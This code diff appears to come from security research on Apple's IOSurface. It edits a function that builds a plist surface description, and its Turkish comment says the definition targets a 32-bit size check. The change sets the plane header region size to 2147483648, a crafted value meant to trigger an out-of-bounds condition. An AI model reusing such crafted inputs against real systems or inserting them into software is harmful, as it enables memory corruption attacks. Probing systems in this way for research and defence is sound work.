@@ -97,7 +97,7 @@ static NSString *normal_xml(void) {
            "</dict></plist>\n";
 }
 
-/* F1OOB 32-bit boyut kontrolunu hedefleyen tekil yuzey tanimi */
+/* Tekil parametre deneyi: yalnizca IOSurfacePlaneHeaderRegionBytesPerSlice = 2147483648 */
 static NSString *build_base_xml(void) {
     return @"<?xml version=\"1.0\" encoding=\"UTF-8\"?>\n"
            "<!DOCTYPE plist PUBLIC \"-//Apple//DTD PLIST 1.0//EN\" "
@@ -117,7 +117,7 @@ static NSString *build_base_xml(void) {
            "<key>IOSurfacePlaneBytesPerRow</key><integer>256</integer>"
            "<key>IOSurfacePlaneSize</key><integer>65536</integer>"
            "<key>IOSurfacePlaneDataRegionBytesPerSlice</key><integer>16384</integer>"
-           "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>1073741824</integer>"
+           "<key>IOSurfacePlaneHeaderRegionBytesPerSlice</key><integer>2147483648</integer>"
            "</dict></array></dict></plist>\n";
 }
 
